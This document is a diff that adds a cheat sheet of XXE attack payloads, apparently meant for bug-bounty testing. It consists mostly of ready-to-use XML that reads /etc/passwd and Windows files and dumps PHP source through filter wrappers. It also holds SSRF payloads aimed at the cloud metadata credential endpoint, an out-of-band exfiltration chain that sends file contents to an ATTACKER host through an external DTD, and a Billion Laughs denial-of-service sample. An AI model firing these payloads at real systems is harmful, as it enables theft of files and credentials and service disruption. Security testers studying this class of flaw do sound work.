@@ -1,0 +1,45 @@
+# XXE (XML External Entity) Payloads
+# Sources: PayloadsAllTheThings, HackTricks. See also ../xxe/ for file-based tooling.
+# Test anywhere XML is parsed: SOAP, SAML, SVG upload, DOCX/XLSX, RSS, REST with Content-Type: application/xml.
+
+# ── Classic in-band file read ─────────────────────────────────────────────────
+<?xml version="1.0"?>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<foo>&xxe;</foo>
+
+# Windows
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]>
+
+# ── PHP wrapper (base64 — reads source without breaking XML on special chars) ──
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php">]>
+
+# ── SSRF via XXE (pivot to internal services / cloud metadata) ────────────────
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/">]>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://127.0.0.1:8080/admin">]>
+
+# ── Blind / OOB exfiltration via external DTD (host evil.dtd on your server) ──
+# Request body:
+<?xml version="1.0"?>
+<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "http://ATTACKER/evil.dtd"> %xxe;]>
+<foo>bar</foo>
+# evil.dtd (on ATTACKER):
+#   <!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
+#   <!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://ATTACKER/?x=%file;'>">
+#   %eval; %exfil;
+
+# ── Parameter-entity error-based (when OOB egress is blocked) ─────────────────
+# evil.dtd:
+#   <!ENTITY % file SYSTEM "file:///etc/passwd">
+#   <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">
+#   %eval; %error;
+
+# ── Billion Laughs (DoS — OUT OF SCOPE on most programs; do NOT fire on prod) ──
+# <!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;...">]>
+
+# ── SVG upload vector (profile picture / image import) ────────────────────────
+# <?xml version="1.0"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+# <svg xmlns="http://www.w3.org/2000/svg"><text>&xxe;</text></svg>
+
+# Confirm OOB with interactsh/Collaborator — a reflected entity is proof; a blind
+# hit on your server is proof. "Could be vulnerable" without a hit is not a report.
